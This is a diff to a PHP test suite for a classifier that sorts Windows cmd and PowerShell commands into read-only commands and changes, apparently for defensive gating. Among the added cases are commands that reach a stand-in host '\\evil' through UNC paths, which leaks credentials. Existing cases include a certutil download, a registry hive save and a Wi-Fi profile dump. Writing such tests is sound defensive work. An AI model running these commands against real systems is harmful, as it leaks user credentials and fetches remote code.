@@ -17,7 +17,7 @@ final class WindowsClassifiersTest extends TestCase {
     /** @return iterable<string, array{string, string}> */
     public static function cmd(): iterable {
         foreach ([
-            'dir', 'DIR /a /s C:\Work', 'dir /o:-d C:\Work', 'type C:\Work\notes.txt', 'Type.exe a.txt',
+            'dir', 'DIR /a /s C:\Work', 'dir /o:-d C:\Work', 'type C:\Work\notes.txt', 'whoami.exe /all',
             'findstr /i /n error C:\logs\app.log', 'findstr /c:timeout app.log', 'where /r C:\Work node',
             'tasklist /v /fo csv', 'systeminfo', 'whoami /all', 'hostname', 'ver', 'vol C:', 'ipconfig /all',
             'netstat -ano', 'tree /f C:\Work', 'getmac /v', 'driverquery /v', 'set', 'set PATH',
@@ -34,6 +34,8 @@ final class WindowsClassifiersTest extends TestCase {
             'reg add HKCU\x', 'reg query \\\\other\HKLM\Software', 'reg save HKCU\x f.hiv', 'sc stop x', 'set X=1',
             'set /a 1+1', 'C:\Windows\System32\whoami.exe', 'netsh wlan show profiles', 'certutil -urlcache -f http://x a',
             'forfiles /c "cmd /c del @file"', 'dir,', 'dir;', 'dir =x',
+            // UNC and device paths reach other machines and send the user's credentials
+            'type \\\\evil\s\x', 'dir //evil/s', 'tree \\\\evil\s', 'findstr /s x \\\\evil\s\*', 'where /r \\\\evil\s x', 'type \\\\?\C:\x', 'dir.exe', 'type.com a.txt', 'set.exe',
         ] as $change) {
             yield $change => [$change, Classification::CHANGE];
         }
@@ -85,6 +87,7 @@ final class WindowsClassifiersTest extends TestCase {
             'pwsh -c Get-Date', 'cmd /c dir', 'Get-Process -ComputerName other', 'Get-Content a.txt # comment',
             'Get-Content a.txt, b.txt', 'Get-Content ~\a.txt', 'Get-Content -Path a.txt --% x', 'Invoke-WebRequest http://x',
             'Microsoft.PowerShell.Management\Get-Content a.txt', 'Get-Help Get-Content -Online',
+            'Get-Content \\\\evil\s\x', 'Test-Path //evil/s', "Get-Content -Path '\\\\evil\\s\\x'", 'Get-FileHash -Path:\\\\evil\s\x',
         ] as $change) {
             yield $change => [$change, Classification::CHANGE];
         }
